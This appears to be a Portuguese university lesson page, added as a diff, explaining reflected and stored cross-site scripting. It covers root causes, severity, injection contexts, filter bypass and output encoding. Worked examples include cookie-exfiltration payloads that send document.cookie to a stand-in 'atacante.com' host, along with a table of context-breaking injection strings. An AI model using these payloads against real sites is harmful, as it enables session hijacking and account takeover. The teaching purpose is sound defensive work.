@@ -1,0 +1,605 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+<head>
+<meta charset="UTF-8">
+<title>XSS — Parte 1: Refletido e Persistido</title>
+<script src="https://cdn.tailwindcss.com"></script>
+<link rel="stylesheet" href="https://cdn.jsdelivr.net/npm/katex@0.16.11/dist/katex.min.css">
+<script defer src="https://cdn.jsdelivr.net/npm/katex@0.16.11/dist/katex.min.js"></script>
+<script defer src="https://cdn.jsdelivr.net/npm/katex@0.16.11/dist/contrib/auto-render.min.js" onload="renderMathInElement(document.body, {delimiters: [{left: '$$', right: '$$', display: true}, {left: '$', right: '$', display: false}]});"></script>
+<style>
+/* Segurança da Informação — shared lesson stylesheet, Tufte-inspired */
+:root {
+  --ink: #1a1a1a;
+  --paper: #fdfbf7;
+  --rule: #d8d2c4;
+  --accent: #8a1f11;
+  --code-bg: #f4f1e8;
+  --muted: #6b6559;
+  --ok: #2f6f4e;
+  --bad: #b8341f;
+  --sans: -apple-system, "Segoe UI", Helvetica, Arial, sans-serif;
+  --serif: "Iowan Old Style", "Palatino Linotype", Palatino, Georgia, serif;
+  --mono: "SF Mono", Menlo, Consolas, monospace;
+}
+* { box-sizing: border-box; }
+body {
+  background: var(--paper);
+  color: var(--ink);
+  font-family: var(--serif);
+  font-size: 19px;
+  line-height: 1.55;
+  padding: 3rem 0 6rem;
+}
+h1, h2, h3 { font-family: var(--sans); font-weight: 700; line-height: 1.2; }
+h1 { font-size: 2.1rem; border-bottom: 3px solid var(--ink); padding-bottom: .4rem; margin-bottom: .3rem; }
+.kicker { font-family: var(--sans); text-transform: uppercase; letter-spacing: .08em; font-size: .78rem; color: var(--muted); margin-bottom: .4rem; }
+h2 { font-size: 1.4rem; margin-top: 2.4rem; border-bottom: 1px solid var(--rule); padding-bottom: .2rem; }
+h3 { font-size: 1.1rem; margin-top: 1.6rem; color: var(--accent); }
+p, li { max-width: 68ch; }
+p, ul, ol, blockquote, pre { margin: 0 0 1.15em; }
+ul, ol { padding-left: 1.4em; }
+ul { list-style: disc; }
+ol { list-style: decimal; }
+li { margin-bottom: .3em; }
+li > ul, li > ol { margin-top: .3em; margin-bottom: 0; }
+a { color: var(--accent); }
+code, pre { font-family: var(--mono); font-size: .88em; }
+code { background: var(--code-bg); padding: .1em .35em; border-radius: 3px; }
+pre { background: var(--code-bg); padding: 1rem; overflow-x: auto; border-left: 3px solid var(--accent); border-radius: 3px; }
+pre code { background: none; padding: 0; }
+blockquote { border-left: 3px solid var(--rule); margin-left: 0; padding-left: 1rem; color: var(--muted); font-style: italic; }
+.sidenote, .marginnote {
+  font-size: .9rem; line-height: 1.5; color: var(--muted); font-family: var(--sans);
+  border-left: 3px solid var(--accent); background: var(--code-bg);
+  padding: .7rem 1rem; border-radius: 4px; margin: 1rem 0;
+}
+table { border-collapse: collapse; width: 100%; margin: 1.2rem 0; font-size: .92rem; }
+th, td { border: 1px solid var(--rule); padding: .5rem .7rem; text-align: left; vertical-align: top; }
+th { background: var(--code-bg); font-family: var(--sans); }
+.callout {
+  border: 1px solid var(--rule); border-left: 4px solid var(--accent);
+  background: var(--code-bg); padding: .9rem 1.1rem; border-radius: 4px; margin: 1.4rem 0;
+}
+.callout.warn { border-left-color: #b8860b; }
+.callout.win { border-left-color: #2f6f4e; }
+.source { font-family: var(--sans); font-size: .8rem; color: var(--muted); }
+.nav {
+  font-family: var(--sans); font-size: .85rem; display: flex; justify-content: space-between;
+  border-top: 1px solid var(--rule); margin-top: 3rem; padding-top: 1rem; color: var(--muted);
+}
+.nav a { text-decoration: none; }
+.ask-teacher {
+  font-family: var(--sans); font-size: .85rem; color: var(--muted);
+  border: 1px dashed var(--rule); padding: .7rem 1rem; border-radius: 4px; margin-top: 2rem;
+}
+.quiz { border: 1px solid var(--rule); border-radius: 6px; padding: 1rem 1.2rem; margin: 1.4rem 0; background: #fff; }
+.quiz summary { font-family: var(--sans); cursor: pointer; font-weight: 600; }
+.quiz .answer { margin-top: .6rem; padding-top: .6rem; border-top: 1px dashed var(--rule); }
+
+
+/* --- exam-prep components (adotado do workspace de Machine Learning) --- */
+.toc { background: #f6f4ee; border: 1px solid var(--rule); border-radius: 6px; padding: 1rem 1.4rem; margin: 1.5rem 0; }
+.toc h3 { margin-top: 0; font-size: .8rem; text-transform: uppercase; letter-spacing: .04em; color: var(--muted); font-family: var(--sans); }
+.toc ol { margin: 0; padding-left: 1.2rem; }
+.toc li { margin-bottom: .2rem; }
+.steps { counter-reset: step; list-style: none; padding-left: 0; }
+.steps li { counter-increment: step; margin-bottom: .6rem; padding-left: 2.2rem; position: relative; }
+.steps li::before {
+  content: counter(step);
+  position: absolute; left: 0; top: 0;
+  width: 1.6rem; height: 1.6rem; border-radius: 50%;
+  background: var(--accent); color: #fff;
+  font-size: .8rem; font-weight: 700; font-family: var(--sans);
+  display: flex; align-items: center; justify-content: center;
+}
+.pegadinha { border-left: 3px solid var(--bad); padding-left: .8rem; margin: .8rem 0; font-size: .92rem; }
+.reconhecer { background: #eef6ee; border-left: 3px solid var(--ok); padding: .6rem .9rem; margin: .8rem 0; font-size: .92rem; border-radius: 4px; }
+.circulo { display: inline-block; border: 2px solid var(--accent); border-radius: 50%; padding: .05em .55em; font-weight: 700; line-height: 1.6; }
+.calc-problem { border: 1px solid var(--rule); border-radius: 6px; padding: 1rem 1.2rem; margin: 1.4rem 0; background: #fff; }
+.calc-problem .prompt { font-family: var(--sans); font-weight: 700; font-size: .88rem; color: var(--muted); margin-bottom: .6rem; }
+.calc-problem .origem { font-size: .85rem; color: var(--muted); font-style: italic; margin-bottom: .6rem; }
+.calc-problem .model-answer { font-size: .95rem; }
+</style>
+</head>
+<body>
+<nav id="teach-sidebar" class="fixed inset-y-0 left-0 z-50 hidden w-72 overflow-y-auto bg-neutral-900 px-3 py-4 lg:block">
+<div class="mb-4 px-2">
+<div class="text-[11px] font-semibold uppercase tracking-wider text-neutral-500">Segurança da Informação</div>
+<a href="../MISSION.md" class="text-[11px] text-neutral-500 hover:text-neutral-300">Mission / Resources &rarr;</a>
+</div>
+<div class="mb-1 px-2 text-[11px] font-semibold uppercase tracking-wider text-amber-500">AV1 — Aplicações Web</div>
+<a href="0001-motivacao-panorama-seguranca-cibernetica.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">01. Motivação e panorama</a>
+
+<a href="0002-protocolo-http.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">02. Protocolo HTTP</a>
+
+<a href="0003-criptografia-simetrica.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">03. Criptografia simétrica</a>
+
+<a href="0004-criptografia-assimetrica.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">04. Criptografia assimétrica</a>
+
+<a href="0005-simetrica-vs-assimetrica-hibrido.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">05. Simétrica vs. assimétrica</a>
+
+<a href="0006-tls-handshake-certificados.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">06. TLS: handshake e certificados</a>
+
+<a href="0007-hsts-e-hardening-https.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">07. HSTS e hardening HTTPS</a>
+
+<a href="0008-falhas-gerenciamento-sessao.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">08. Falhas de gerenciamento de sessão</a>
+
+<a href="0009-falhas-mecanismo-autenticacao.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">09. Falhas de autenticação</a>
+
+<a href="0010-falhas-controle-acesso.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">10. Falhas de controle de acesso</a>
+
+<a href="0011-xss-parte-1-refletido-persistido.html" data-current='1' class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">11. XSS — Parte 1</a>
+
+<a href="0012-xss-parte-2-dom-based.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">12. XSS — Parte 2 (DOM)</a>
+
+<a href="0013-csrf-e-cors.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">13. CSRF e CORS</a>
+
+<a href="0014-sql-injection-parte-1-union-error.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">14. SQLi — Parte 1</a>
+
+<a href="0015-sql-injection-parte-2-blind.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">15. SQLi — Parte 2 (Blind)</a>
+
+<a href="0016-injecao-xml-xxe.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">16. Injeção de XML (XXE)</a>
+
+<div class="mb-1 mt-4 px-2 text-[11px] font-semibold uppercase tracking-wider text-neutral-500">AV2 — em breve</div>
+<p class="px-2 text-[12px] text-neutral-600 italic">Corrupção de memória fica para depois.</p>
+<div class="mb-1 mt-4 px-2 text-[11px] font-semibold uppercase tracking-wider text-sky-500">Simulados (V/F)</div>
+<a href="../simulados/simulado-2026-1.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">2026.1 (gabarito real)</a>
+
+<a href="../simulados/simulado-2025-2.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">2025.2 (gabarito oficial)</a>
+
+<a href="../simulados/simulado-2025-1.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">2025.1</a>
+
+<div class="mb-1 mt-4 px-2 text-[11px] font-semibold uppercase tracking-wider text-emerald-500">Referência rápida</div>
+<a href="../reference/http-taxonomia-vulnerabilidades-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">HTTP: taxonomia de vulnerabilidades</a>
+
+<a href="../reference/tls-https-hsts-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">TLS / HTTPS / HSTS</a>
+
+<a href="../reference/sessao-autenticacao-controle-acesso-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">Sessão / Auth / Controle de acesso</a>
+
+<a href="../reference/xss-cheat-sheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">XSS</a>
+
+<a href="../reference/csrf-cors-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">CSRF / CORS</a>
+
+<a href="../reference/sql-injection-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">SQL Injection</a>
+
+<a href="../reference/xxe-cheatsheet.html" class="sidebar-link block truncate rounded px-2 py-1 text-[13px] leading-snug text-neutral-300 hover:bg-neutral-700 hover:text-white">XXE</a>
+
+</nav>
+<button id="teach-sidebar-toggle" class="fixed left-3 top-3 z-50 rounded bg-neutral-900 px-3 py-2 text-xs text-white lg:hidden">&#9776; Lições</button>
+<script>
+(function(){
+  var sb = document.getElementById('teach-sidebar');
+  var btn = document.getElementById('teach-sidebar-toggle');
+  btn.addEventListener('click', function(){ sb.classList.toggle('hidden'); });
+  var here = location.pathname.split('/').pop();
+  document.querySelectorAll('#teach-sidebar a.sidebar-link').forEach(function(a){
+    var target = a.getAttribute('href').split('/').pop();
+    if (target === here) { a.classList.add('bg-neutral-700','text-white','font-semibold'); }
+  });
+})();
+</script>
+<div class="lg:pl-72"><div class="mx-auto max-w-[1100px] px-4 sm:px-8 lg:px-12">
+
+
+<p class="kicker">Aula 11 · Segurança da Informação · Cross-Site Scripting</p>
+<h1>Cross-Site Scripting — Parte 1: Refletido e Persistido</h1>
+
+<p class="callout win">
+Você já resolveu os labs do PortSwigger Academy de <em>reflected XSS into HTML context with nothing encoded</em> e
+<em>stored XSS into HTML context with nothing encoded</em> — ou seja, já sabe encontrar o parâmetro vulnerável e
+escrever <code>&lt;script&gt;alert(1)&lt;/script&gt;</code>. Esta lição não repete isso. O objetivo aqui é a
+<strong>teoria por trás do vetor</strong>: por que XSS é uma falha de <em>confusão entre dado e código</em>, por que
+persistido é estruturalmente mais perigoso que refletido mesmo com o payload idêntico, e como o contexto de injeção
+determina qual payload funciona.
+</p>
+
+<div class="toc">
+<h3>Nesta aula</h3>
+<ol>
+<li><a href="#taxonomia">Onde o XSS se encaixa: injeção no cliente vs. injeção no servidor</a></li>
+<li><a href="#modelo-confianca">XSS não é "injetar HTML" — é quebrar o modelo de confiança do browser</a></li>
+<li><a href="#vetor-requisicoes">O vetor: quantas requisições HTTP estão envolvidas?</a></li>
+<li><a href="#mais-grave">Por que persistido tende a ser mais grave, payload por payload</a></li>
+<li><a href="#contexto-injecao">Contexto de injeção: por que "escapar &lt; e &gt;" não é a resposta completa</a></li>
+<li><a href="#bypass-filtro">Por que bloquear &lt;script&gt; na entrada não resolve</a></li>
+<li><a href="#html-entities">Mitigação estrutural: HTML Entities</a></li>
+<li><a href="#samy-worm">Caso real: o Samy Worm — quando XSS persistido se autopropaga</a></li>
+<li><a href="#impacto">Impacto: o que dá para fazer com um XSS</a></li>
+</ol>
+</div>
+
+<h2 id="taxonomia">Onde o XSS se encaixa: injeção no cliente vs. injeção no servidor</h2>
+<p>
+O slide oficial (<code>0x06-injecao-de-HTML-JS-full.pdf</code>) abre o assunto de um jeito mais amplo do que
+"XSS": antes de entrar em HTML/JavaScript, ele estabelece a divisão que a <a
+href="0014-sql-injection-parte-1-union-error.html#taxonomia">Aula 14 (SQL Injection)</a> depois retoma
+explicitamente como "apresentada em aulas anteriores" — ou seja, <strong>esta é a aula de origem dessa
+taxonomia</strong>. No nível mais alto de abstração, toda falha de injeção de código se divide em <strong>injeção
+no cliente</strong> e <strong>injeção no servidor</strong>.
+</p>
+<ul>
+<li><strong>Injeção no cliente:</strong> "ocorre quando um atacante é capaz de injetar código executável pelo
+cliente (browser) de uma vítima dentro do contexto de uma aplicação vulnerável" — é a categoria onde o XSS vive.</li>
+<li><strong>Injeção no servidor:</strong> "a possibilidade de manipular a geração de [código] de modo a realizar
+ações não previstas originalmente pela aplicação, no sistema de gerenciamento de banco de dados, etc." — exemplos
+citados pelo professor: injeção de template, GraphQL, cabeçalho HTTP, XPath, SQL, comandos no SO, SMTP, XML, LDAP,
+NoSQL, etc. (lista detalhada, com SQLi como instância central, na <a
+href="0014-sql-injection-parte-1-union-error.html#taxonomia">Aula 14</a>).</li>
+</ul>
+<p>
+Já as injeções no lado do cliente são, no próprio texto do slide, "mais restritas em tipos": tipicamente
+<strong>HTML, JavaScript e CSS</strong>, sendo a injeção de HTML/JavaScript — isto é, XSS — a mais predominante.
+</p>
+<div class="reconhecer">
+<strong>Nuance fácil de esquecer:</strong> injeção de CSS também é citada, no mesmo slide, como categoria própria de
+injeção no cliente, distinta de XSS — mesmo sem lição dedicada nesta workspace. Se a prova perguntar "quais tipos
+de injeção no lado do cliente o professor citou", a resposta completa é HTML, JavaScript <em>e CSS</em>, não só
+"XSS".
+</div>
+<p>
+Dentro da injeção de HTML/JavaScript, o slide detalha as três variantes que estruturam esta lição e a próxima —
+nas palavras exatas do professor:
+</p>
+<blockquote>
+<strong>Refletida:</strong> "Acontece quando, a partir de dados informados pelo cliente, é possível manipular a
+resposta HTTP de modo a incluir código HTML/JavaScript de maneira arbitrária."<br>
+<strong>Persistida:</strong> "Acontece quando um atacante é capaz de cadastrar na aplicação vulnerável um payload
+contendo código HTML/JavaScript que eventualmente será executado pelo cliente."<br>
+<strong>DOM-Based:</strong> "Acontece quando uma manipulação incorreta ocorre na manipulação de dados do lado do
+cliente." (tratada em profundidade na <a href="0012-xss-parte-2-dom-based.html">Aula 12</a>.)
+</blockquote>
+<div class="pegadinha">
+<strong>Pegadinha:</strong> uma pergunta de prova pode pedir para classificar um tipo de injeção citado só de
+passagem (ex.: "XPath injection é injeção no cliente ou no servidor?") sem que ele nunca tenha sido aprofundado em
+aula. Resposta: servidor — mesma família estrutural de SQL Injection (mistura de dado e sintaxe de consulta), só
+que interpretada por um parser XPath em vez de um SGBD.
+</div>
+
+<h2 id="modelo-confianca">XSS não é "injetar HTML" — é quebrar o modelo de confiança do browser</h2>
+<p>
+O browser confia que tudo o que chega dentro da resposta de <code>https://banco.com</code> foi escrito pelo
+<code>banco.com</code>. Same-Origin Policy protege o usuário de scripts de <em>outras</em> origens lerem seus dados —
+mas não protege contra um script que a <em>própria</em> origem serviu, mesmo que esse script tenha sido, na
+prática, escrito pelo atacante e apenas hospedado pela aplicação vulnerável. XSS é a técnica de fazer a aplicação
+legítima "co-assinar" código do atacante.
+</p>
+<p>
+A causa raiz, em todos os subtipos, é a mesma: <strong>dado controlado pelo usuário é colocado em uma posição de
+saída onde será interpretado como código/marcação, sem a codificação (encoding) apropriada para aquele
+contexto</strong>. É conceitualmente idêntico à causa raiz de SQL Injection — mistura de dado e sintaxe — só que o
+"interpretador" é o parser HTML/JS do navegador da vítima, não o banco de dados. Classificação formal:
+OWASP A03:2021 (Injection), <code>CWE-79</code>.
+</p>
+<div class="reconhecer">
+<strong>Não confundir com CSRF:</strong> a causa raiz de XSS é o <strong>navegador confiando
+nos dados vindos do servidor</strong> (falta de encoding). CSRF é a confiança na direção
+oposta — é o <strong>servidor confiando no navegador</strong> (assume que uma requisição com
+o cookie certo foi intencional). Mesma superfície (cliente, cookie de sessão), causas raízes
+opostas — "CSRF e XSS têm a mesma causa raiz" é uma pegadinha de prova clássica, ver
+<a href="0013-csrf-e-cors.html#csrf-vs-cors">Aula 13</a> para a formulação completa.
+</div>
+
+<h2 id="vetor-requisicoes">O vetor: quantas requisições HTTP estão envolvidas?</h2>
+<p>
+A distinção mais útil entre refletido e persistido não é "onde" o bug está no código, é <strong>quantas
+requisições HTTP separam a injeção da execução</strong>.
+</p>
+<div class="reconhecer">
+<strong>Como reconhecer no código/comportamento:</strong> refletido = o payload só existe na resposta <em>daquela
+mesma requisição</em> que o carrega — parâmetro de URL ecoado na página, sem gravação. Teste enviando o payload e
+depois visite a página de novo, sem o parâmetro: se o payload sumir, é refletido. Persistido = o payload sobrevive
+a uma requisição de leitura totalmente separada — você grava (POST em comentário/perfil/campo de suporte) e, numa
+segunda requisição limpa, possivelmente de outra sessão ou navegador, o payload já vem embutido na resposta, lido
+de um banco/arquivo/cache.
+</div>
+
+<h3>Refletido: uma única requisição</h3>
+<p>
+No refletido, o payload viaja <em>dentro</em> da própria requisição que a vítima faz (query string, corpo de POST,
+até header). O servidor pega esse dado e o devolve, sem tratamento, na resposta daquela mesma requisição. Não há
+armazenamento — se a vítima não fizer exatamente aquela requisição maliciosa, o ataque nunca acontece.
+</p>
+<div class="calc-problem">
+<div class="prompt">Exemplo resolvido — payload refletido via query string</div>
+<div class="origem">De onde vem: query string <code>buscar</code> de um endpoint de busca fictício, mesmo padrão do
+lab <em>reflected XSS into HTML context with nothing encoded</em> que você já resolveu no PortSwigger Academy.</div>
+<div class="model-answer">
+<pre><code>GET /produtos?buscar=&lt;script&gt;document.location="https://atacante.com/"+document.cookie&lt;/script&gt; HTTP/1.1
+Host: ecommerce.com.br</code></pre>
+<p>
+<span class="circulo">1</span> O payload inteiro viaja dentro da própria requisição — não há gravação em lugar
+nenhum. <span class="circulo">2</span> <code>document.location=...+document.cookie</code> redireciona o navegador
+da vítima para o servidor do atacante, levando o cookie de sessão embutido na própria URL de destino.
+</p>
+</div>
+</div>
+<p>
+Isso implica uma restrição prática importante: o atacante <strong>precisa entregar a URL maliciosa à vítima</strong>
+— phishing, link em e-mail, mensagem em outro site. Sem engenharia social ou um canal de distribuição do link, o
+refletido não dispara sozinho.
+</p>
+<div class="sidenote">
+No seu pentest (<code>V-01 — Reflected XSS</code>), os pontos afetados eram <code>/painel?q=</code> e
+<code>/notas?filtro=</code>, classificados como severidade <strong>Alta</strong> — não Crítica. Isso não é acaso:
+falta o fator "dispara sozinho para qualquer usuário" que eleva a severidade do stored.
+</div>
+
+<h3>Persistido (stored / second-order): duas fases, dois usuários</h3>
+<p>
+No persistido, existem duas requisições distintas, possivelmente de duas pessoas diferentes e separadas no tempo:
+</p>
+<ol class="steps">
+<li><strong>Fase de injeção:</strong> o atacante envia o payload para um endpoint que <em>grava</em> o dado (comentário,
+nome de perfil, mensagem, log, campo de suporte). A resposta dessa requisição normalmente nem executa nada.</li>
+<li><strong>Fase de disparo:</strong> qualquer usuário — inclusive um que nunca teve contato com o atacante — acessa
+a página que lê e renderiza esse dado armazenado. O payload executa no contexto <em>daquele</em> visitante.</li>
+</ol>
+<div class="calc-problem">
+<div class="prompt">Exemplo resolvido — payload persistido em campo de comentário</div>
+<div class="origem">De onde vem: adaptado de Tempest/SideChannel, "Cross-site Scripting (XSS), variants and
+correction" (2022) — fluxo típico de injeção via campo de comentário de blog, mesma lógica do lab
+<em>stored XSS into HTML context with nothing encoded</em> que você resolveu.</div>
+<div class="model-answer">
+<pre><code>POST /publicacao-xpto/comentario HTTP/1.1
+Host: blog-vulneravel.com.br
+Cookie: sessao={VALOR}
+
+mensagem=&lt;script&gt;document.write('&lt;img src="https://atacante.com/?c='+document.cookie+'"&gt;')&lt;/script&gt;</code></pre>
+<p>
+Note a técnica: em vez de exfiltrar via <code>fetch</code>/XHR (que pode ser bloqueado por CSP mais cedo, como você
+verá na Parte 2), <span class="circulo">1</span> o payload escreve uma tag <code>&lt;img&gt;</code> cujo
+<code>src</code> é a URL do atacante concatenada com <code>document.cookie</code>.
+<span class="circulo">2</span> O navegador tenta carregar a "imagem", e isso por si só já é uma requisição GET para
+o servidor do atacante — exfiltração sem precisar de JavaScript assíncrono sofisticado.
+</p>
+</div>
+</div>
+
+<h2 id="mais-grave">Por que persistido tende a ser mais grave, payload por payload</h2>
+<div class="callout">
+O slide oficial resume esse ponto numa frase direta, logo depois do exemplo de blog: <em>"Note que todos os
+ataques possíveis no XSS refletido também estão presentes no XSS persistido, mudando apenas a forma como o
+payload é entregue para a vítima."</em> Ou seja: não existe um "ataque exclusivo de refletido" — o conjunto de
+payloads e técnicas é o mesmo nas duas variantes; o que muda é o canal de entrega (link malicioso forjado vs. dado
+já gravado) e, por consequência, o alcance.
+</div>
+<div class="callout warn">
+<strong>O mesmo <code>&lt;script&gt;</code> pode valer "Alta" em um caso e "Crítica" no outro</strong> — a diferença
+não está no payload, está na distribuição do impacto:
+<ul>
+<li><strong>Alcance automático:</strong> refletido exige que a vítima clique num link específico, forjado para ela.
+Persistido dispara para <em>todo mundo</em> que visitar a página normalmente — sem link malicioso nenhum.</li>
+<li><strong>Alvo de alto privilégio sem engenharia social direcionada:</strong> se um admin lê o "aviso" ou a
+"mensagem" armazenada como parte do trabalho normal dele, o atacante comprometeu uma conta privilegiada sem
+precisar convencer especificamente o admin de nada.</li>
+<li><strong>Persistência:</strong> o payload refletido morre com a requisição. O persistido continua ativo — dia
+após dia, para cada novo visitante — até alguém encontrar e remover o dado malicioso do armazenamento.</li>
+</ul>
+</div>
+<p>
+Isso é exatamente o que se vê no seu próprio relatório de pentest — ver exemplo abaixo.
+</p>
+<div class="pegadinha">
+<strong>Pegadinha:</strong> não assuma que "refletido" é automaticamente menos grave que "persistido" só pela
+definição de livro-texto. Severidade depende de <em>quem</em> é atingido e do alcance do payload, não do rótulo da
+categoria. O mesmo <code>CWE-79</code> pode virar Alta ou Crítica dependendo do cenário — é por isso que o seu
+relatório trata V-01 e V-02 com severidades diferentes mesmo sendo os dois "só" XSS.
+</div>
+<div class="calc-problem">
+<div class="prompt">Achado real do seu pentest — por que a mesma técnica (XSS) recebeu severidades diferentes</div>
+<div class="origem">De onde vêm os valores: seu próprio relatório de pentest, achados <code>V-01</code> e
+<code>V-02</code>.</div>
+<div class="model-answer">
+<p>
+<code>V-01 (Reflected XSS)</code> em <code>/painel?q=</code> e <code>/notas?filtro=</code> → severidade
+<span class="circulo">Alta</span>. <code>V-02 (Stored XSS em avisos e mensagens)</code> → severidade
+<span class="circulo">Crítica</span>, com a justificativa explícita "payload persistente executa para diferentes
+usuários, incluindo perfis privilegiados". A teoria bate com a prática que você já documentou: mesma causa raiz
+(<code>CWE-79</code>), severidade diferente por causa do alcance/distribuição do impacto, não da técnica em si.
+</p>
+</div>
+</div>
+
+<h2 id="contexto-injecao">Contexto de injeção: por que "escapar <code>&lt;</code> e <code>&gt;</code>" não é a resposta completa</h2>
+<p>
+Os dois labs que você resolveu foram <em>"into HTML context with nothing encoded"</em> — ou seja, o dado cai
+diretamente no corpo de uma tag HTML, e <code>&lt;script&gt;alert(1)&lt;/script&gt;</code> funciona puro. Mas a
+mesma classe de bug muda de forma dependendo de <strong>onde exatamente</strong> a string do usuário aterrissa no
+HTML gerado:
+</p>
+<table>
+<tr><th>Contexto</th><th>Como o dado aparece no HTML gerado</th><th>Ideia do payload</th></tr>
+<tr><td>Corpo HTML (seus labs)</td><td><code>&lt;p&gt;ENTRADA&lt;/p&gt;</code></td><td><code>&lt;script&gt;...&lt;/script&gt;</code> direto</td></tr>
+<tr><td>Valor de atributo</td><td><code>&lt;input value="ENTRADA"&gt;</code></td><td>fechar a aspa/tag antes: <code>"&gt;&lt;img src=x onerror=...&gt;</code></td></tr>
+<tr><td>Dentro de string JS</td><td><code>var x = "ENTRADA";</code></td><td>fechar a string: <code>";alert(1)//</code></td></tr>
+<tr><td>URL / atributo <code>href</code></td><td><code>&lt;a href="ENTRADA"&gt;</code></td><td>esquema <code>javascript:alert(1)</code></td></tr>
+</table>
+<ol class="steps">
+<li>Identifique onde a entrada aterrissa no HTML/JS gerado (view-source, inspecionar elemento, ou observar erro de sintaxe/comportamento).</li>
+<li>Classifique o contexto: corpo HTML, valor de atributo, dentro de string JS, ou URL/href.</li>
+<li>Escolha o payload que primeiro "fecha" a sintaxe atual daquele contexto (aspa, tag, parêntese) antes de injetar código novo.</li>
+<li>Envie o payload e confirme execução (<code>alert</code>/<code>confirm</code>) — se falhar, ajuste o caractere de fechamento ou tente uma tag/sink alternativo.</li>
+<li>Registre o contexto exato e o payload funcional — o mesmo campo pode exigir payloads diferentes em páginas parecidas, e o mesmo campo pode mudar de contexto conforme o valor.</li>
+</ol>
+<p>
+O contexto "string JS" e o "URL/href" você já encontrou nos labs de DOM-based (que são o assunto da Parte 2) — a
+diferença ali é que quem monta a string ou o link é <em>JavaScript no cliente</em>, não o template do servidor. A
+técnica de "fechar o que veio antes e injetar algo novo" é a mesma lógica em todos os casos; o que muda é o
+caractere/sequência que fecha o contexto atual.
+</p>
+
+<h2 id="bypass-filtro">Por que bloquear <code>&lt;script&gt;</code> na entrada não resolve</h2>
+<p>
+O artigo da Tempest que documenta esse vetor descreve o ciclo típico de bypass de filtro: a aplicação tenta
+remover ou bloquear <code>&lt;script&gt;</code> na entrada; o atacante testa variações (tags alternativas com
+handlers de evento — <code>&lt;img onerror&gt;</code>, <code>&lt;svg onload&gt;</code> —, variação de
+maiúsculas/minúsculas, encoding) até achar o que passa pelo filtro sem perder a capacidade de executar JS. Duas
+falhas estruturais tornam esse jogo de gato-e-rato perdedor para quem defende:
+</p>
+<ol>
+<li><strong>Blocklist é enumerar o infinito.</strong> Existem dezenas de tags/atributos que disparam execução de
+script (veja o cheat sheet de referência desta workspace) — bloquear uma lista fixa deixa sempre uma variante de
+fora.</li>
+<li><strong>Sanitizar só na entrada ignora dados antigos.</strong> Se o filtro foi adicionado depois que a
+aplicação já estava em produção, registros gravados antes da correção continuam com payload malicioso salvo no
+banco — sanitização de entrada nunca "olha para trás".</li>
+</ol>
+<div class="pegadinha">
+<strong>Pegadinha:</strong> um filtro que bloqueia <code>&lt;script&gt;</code> (ou faz "sanitização" na entrada) não
+é o mesmo que estar protegido contra XSS. É comum, em código real ou em prova, ver uma blocklist e concluir "esse
+campo está seguro" — mas blocklist só cobre as variantes que quem escreveu o filtro já pensou em bloquear
+(<code>&lt;img onerror&gt;</code>, <code>&lt;svg onload&gt;</code>, variação de maiúsculas, encoding continuam de
+fora). A defesa estruturalmente correta é encoding de saída sensível a contexto, não uma lista de bloqueio na
+entrada.
+</div>
+<p>
+A correção estruturalmente correta é <strong>codificar na saída, de acordo com o contexto</strong> (HTML entity
+encoding para corpo HTML, atributo, etc. — detalhado no cheat sheet de referência), não tentar adivinhar e
+bloquear payloads na entrada. Sanitização de entrada (ex.: normalizar formato de e-mail) continua válida como
+camada extra, mas não substitui encoding de saída.
+</p>
+
+<h2 id="html-entities">Mitigação estrutural: HTML Entities</h2>
+<p>
+O slide oficial chama a correção estrutural do XSS pelo nome que a própria história do HTML sugere: <strong>HTML
